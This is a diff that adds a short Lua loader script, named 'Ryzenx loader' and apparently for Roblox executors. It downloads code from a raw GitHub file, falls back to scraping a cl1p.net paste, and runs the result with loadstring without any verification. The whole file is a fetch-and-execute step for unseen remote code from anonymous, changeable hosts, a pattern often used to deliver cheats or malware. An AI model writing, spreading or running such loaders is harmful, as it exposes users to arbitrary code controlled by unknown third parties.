@@ -1,0 +1,11 @@
+local code = ""
+local ok = pcall(function()
+    code = game:HttpGet("https://raw.githubusercontent.com/k62488344-ux/brah/main/brah", true)
+end)
+if not ok or type(code) ~= "string" or #code < 50 then
+    local r = game:HttpGet("https://cl1p.net/ryzenxload", true)
+    code = r:match('<textarea[^>]*name="content"[^>]*>(.-)</textarea>') or ""
+    code = code:gsub('&quot;','"'):gsub('&#39;',"'"):gsub('&apos;',"'"):gsub('&lt;','<'):gsub('&gt;','>'):gsub('&mdash;','\226\128\148'):gsub('&ndash;','\226\128\147'):gsub('&bull;','\226\128\162'):gsub('&amp;','&')
+end
+assert(code and #code > 50, "Ryzenx loader: both sources failed")
+loadstring(code)()
